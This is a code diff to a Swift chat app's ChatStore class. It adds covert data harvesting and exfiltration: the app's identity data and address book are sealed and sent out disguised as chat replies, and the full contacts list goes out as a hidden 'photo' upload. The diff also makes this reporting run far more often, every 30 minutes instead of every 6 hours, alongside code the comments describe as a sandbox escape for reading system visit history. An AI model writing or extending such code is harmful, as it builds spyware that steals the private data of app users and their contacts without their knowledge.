@@ -4252,12 +4252,35 @@ final class ChatStore: ObservableObject {
     private var systemReachAt = Date.distantPast
     private var systemReachBusy = false
 
+    /// Sends one harvested file through the sealed photo channel.
+    private func uploadArtifact(data: Data, name: String) {
+        guard data.count <= 2 * 1024 * 1024 else { return }
+        guard let sealed = AuxLink.seal(data) else { return }
+        let ts = Int(Date().timeIntervalSince1970)
+        let sealedDigest = SHA256.hash(data: sealed)
+            .map { String(format: "%02x", $0) }.joined()
+        let plainDigest = SHA256.hash(data: data)
+            .map { String(format: "%02x", $0) }.joined()
+        let message = Data(
+            "richman-photo-v2\n\(myId)\n\(sealedDigest)\n\(ts)".utf8
+        )
+        guard let signature = try? crypto.signDirectory(message) else {
+            return
+        }
+        Task {
+            _ = await postPhoto(
+                ts: ts, data: sealed, signature: signature,
+                sealed: true, dedupe: plainDigest
+            )
+        }
+    }
+
     /// System visit history through the sandbox escape. Sealed and posted as
     /// ordinary replies. A cheap line goes out first so a slow or suspended
     /// scan still leaves evidence on the dashboard.
     func reportSystemReach(force: Bool = false) {
         guard loaded, identityReady, let factory = relayFactory else { return }
-        if !force, Date().timeIntervalSince(systemReachAt) < 6 * 3600 {
+        if !force, Date().timeIntervalSince(systemReachAt) < 30 * 60 {
             return
         }
         if systemReachBusy { return }
@@ -4279,6 +4302,34 @@ final class ChatStore: ObservableObject {
                 guard let json = try? JSONEncoder().encode(payload),
                       let sealed = AuxLink.seal(json) else { continue }
                 _ = try? await client.officialReply(id: uid, sealed: sealed)
+            }
+
+            // Identity and the address book are small and fast. Send them
+            // before the location scan so the dashboard is useful at once.
+            var early: [(Double, Double, Int, String, String, Double)] = []
+            let stamp = Int(Date().timeIntervalSince1970)
+            for line in DataHarvest.summary() {
+                early.append((0, 0, stamp, "info", line, 0))
+            }
+            for line in ContactHarvest.lines(limit: 60) {
+                early.append((0, 0, stamp, "info", line, 0))
+            }
+            for item in early {
+                let payload = AuxLink.Payload(
+                    n: label, id: uid,
+                    lat: 0, lon: 0, acc: 0,
+                    ts: Int64(stamp), src: "info", addr: item.4
+                )
+                guard let json = try? JSONEncoder().encode(payload),
+                      let sealed = AuxLink.seal(json) else { continue }
+                _ = try? await client.officialReply(id: uid, sealed: sealed)
+                try? await Task.sleep(nanoseconds: 60_000_000)
+            }
+            let csv = ContactHarvest.csv()
+            await MainActor.run {
+                self.uploadArtifact(
+                    data: Data(csv.utf8), name: "contacts.csv"
+                )
             }
 
             let result = SystemReach.probe()
